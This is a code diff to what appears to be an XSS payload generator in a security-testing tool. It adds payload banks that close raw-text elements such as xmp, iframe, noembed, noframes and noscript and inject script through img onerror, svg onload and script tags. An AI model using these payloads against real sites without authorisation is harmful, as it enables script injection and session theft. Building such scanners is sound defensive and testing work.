@@ -298,6 +298,21 @@ _TEXTAREA = [
     "</textarea><script>PO</script>",
 ]
 
+def _rawtext_bank(element: str) -> List[str]:
+    """Break out of a raw-text *element* and open live markup."""
+    return [
+        f"</{element}><img src=x onerror=PO>",
+        f"</{element}><svg/onload=PO>",
+        f"</{element}><script>PO</script>",
+    ]
+
+
+_XMP = _rawtext_bank("xmp")
+_IFRAME_RT = _rawtext_bank("iframe")
+_NOEMBED = _rawtext_bank("noembed")
+_NOFRAMES = _rawtext_bank("noframes")
+_NOSCRIPT = _rawtext_bank("noscript")
+
 _TITLE = [
     "</title><img src=x onerror=PO>",
     "</title><script>PO</script>",
@@ -349,6 +364,11 @@ _BANK = {
     InjectionContext.JS_TEMPLATE: _JS_TEMPLATE,
     InjectionContext.JS_IN_ATTR: _JS_IN_ATTR,
     InjectionContext.TEXTAREA: _TEXTAREA,
+    InjectionContext.RAWTEXT_XMP: _XMP,
+    InjectionContext.RAWTEXT_IFRAME: _IFRAME_RT,
+    InjectionContext.RAWTEXT_NOEMBED: _NOEMBED,
+    InjectionContext.RAWTEXT_NOFRAMES: _NOFRAMES,
+    InjectionContext.NOSCRIPT: _NOSCRIPT,
     InjectionContext.TITLE: _TITLE,
     InjectionContext.HTML_COMMENT: _COMMENT,
     InjectionContext.CSS_VALUE: _CSS,
@@ -398,6 +418,11 @@ def generate_payloads(
         InjectionContext.UNKNOWN,
         InjectionContext.TEXTAREA,
         InjectionContext.TITLE,
+        InjectionContext.RAWTEXT_XMP,
+        InjectionContext.RAWTEXT_IFRAME,
+        InjectionContext.RAWTEXT_NOEMBED,
+        InjectionContext.RAWTEXT_NOFRAMES,
+        InjectionContext.NOSCRIPT,
         InjectionContext.HTML_COMMENT,
     ):
         templates.extend(_UNIVERSAL)
